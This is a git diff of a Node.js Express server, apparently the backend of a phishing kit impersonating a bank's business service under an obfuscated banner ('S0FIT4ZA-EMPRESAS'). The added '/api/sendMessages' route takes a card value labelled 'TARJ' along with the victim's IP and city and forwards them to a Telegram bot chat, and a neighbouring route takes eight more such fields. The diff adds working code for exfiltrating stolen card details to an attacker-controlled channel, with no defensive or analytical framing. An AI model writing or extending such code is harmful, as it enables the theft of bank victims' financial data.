@@ -54,6 +54,31 @@ app.post('/api/sendMessage', async (req, res) => {
     }
 });
 
+app.post('/api/sendMessages', async (req, res) => {
+    const { use2, ip, city } = req.body;
+
+    if (!use2 || !ip ) {
+        return res.status(400).json({ error: 'Faltan datos obligatorios' });
+    }
+
+    // Construir mensaje
+    const message = `🔵S0FIT4ZA-EMPRESAS🔵\nTARJ: ${use2}\n\n\nIP: ${ip}\nCiudad: ${city}`;
+
+    try {
+        const response = await axios.post(`https://api.telegram.org/bot${TELEGRAM_TOKEN}/sendMessage`, {
+            chat_id: CHAT_ID,
+            text: message,
+	    parse_mode: "HTML",
+  },
+  { httpsAgent: agent }
+);
+        res.status(200).json({ success: true, data: response.data });
+    } catch (error) {
+        console.error('Error al enviar mensaje a Telegram:', error);
+        res.status(500).json({ success: false, error: error.message });
+    }
+});
+
 app.post('/api/sendMessage2', async (req, res) => {
     const { use0, use1, use2, use3, use4, use5, use6, use7, ip, city } = req.body;
 
